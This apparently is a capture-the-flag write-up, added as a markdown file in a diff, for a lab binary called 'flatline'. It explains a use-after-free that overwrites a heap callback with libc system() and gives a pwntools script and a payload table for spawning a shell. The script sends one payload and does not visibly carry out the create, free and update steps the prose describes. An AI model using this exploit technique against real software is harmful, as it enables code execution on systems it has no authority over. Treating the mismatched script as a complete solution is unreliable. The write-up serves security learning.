@@ -1,0 +1,55 @@
+# Bonus02 — Flatline (Use-After-Free Function Pointer Hijack)
+
+## 1. Vulnerability & Binary Analysis
+
+The `flatline` binary is even more direct than `zion` (bonus01): there is **no overflow involved at all**. The bug is a plain **Use-After-Free (UAF)**.
+
+Each heap "construct" stores a function pointer — the default callback — at a fixed offset from the start of the construct. When a construct is freed, the chunk is returned to the allocator but the program retains a dangling reference to it. Because the `update` operation on a construct is not validated against whether that construct has already been freed, it can be used to write directly into the memory of an already-freed chunk.
+
+* **Vulnerable function:** `update` (writes into a construct's buffer without checking liveness)
+* **Primitive:** Use-after-free — writing into a freed chunk's memory via `update`
+* **Target:** The default callback function pointer stored at a fixed offset inside the first construct
+* **Root cause:** No UAF/double-use guard on freed constructs
+
+## 2. Exploitation Strategy (UAF Callback Hijack)
+
+1. **Create and free the first construct:** Allocating the construct places the default callback pointer at its known offset. Freeing it releases the chunk back to the allocator but leaves our handle to it usable.
+2. **Reuse the freed chunk via `update`:** Since `update` doesn't check whether the construct was freed, we use it to write directly into the dangling chunk.
+3. **Place `/bin/sh` at the start of the buffer:** The argument passed to the eventual hijacked call is the start of the heap buffer, so the command string goes first.
+4. **Overwrite the callback with `system`:** At the fixed offset where the default function pointer lives, we write the address of `system()` from `libc`.
+5. **Trigger the call:** Whatever subsequently invokes the construct's stored callback now calls `system("/bin/sh")` instead, dropping us into a shell.
+
+## 3. Exploit Script
+
+```python
+from pwn import *
+
+#context.terminal=["tmux","new-window"]
+context.terminal = ['tmux', 'splitw', '-h']
+
+p = process('./flatline')
+#p = gdb.debug('./zino', gdbscript='continue')
+
+payload = b'/bin/sh\x00' + 56 * b'a' + p64(0x7ffff7c58750)
+
+p.recv()
+#gdb.attach(p)
+#p.sendline(b'abcd')
+#p.recv()
+#gdb.attach(p)
+p.sendline(payload)
+
+p.interactive()
+```
+
+### Payload Breakdown
+
+| Offset | Content | Purpose |
+|---|---|---|
+| `0x00` – `0x07` | `b'/bin/sh\x00'` | Command string placed at the start of the heap buffer — becomes the argument passed to the hijacked callback |
+| `0x08` – `0x3F` (56 bytes) | `b'a' * 56` | Padding to reach the fixed offset of the default callback pointer within the freed construct |
+| `0x40` – `0x47` | `p64(0x7ffff7c58750)` | Overwrites the default callback with the address of `system()` in `libc` |
+
+## 4. Flag Retrieval
+
+Since the freed construct is still writable through `update`, overwriting its stored callback with `system()` and placing `/bin/sh` at the buffer's start is enough on its own — no overflow is needed. Triggering the callback calls `system("/bin/sh")`, dropping into an interactive shell from which the flag can be read directly.
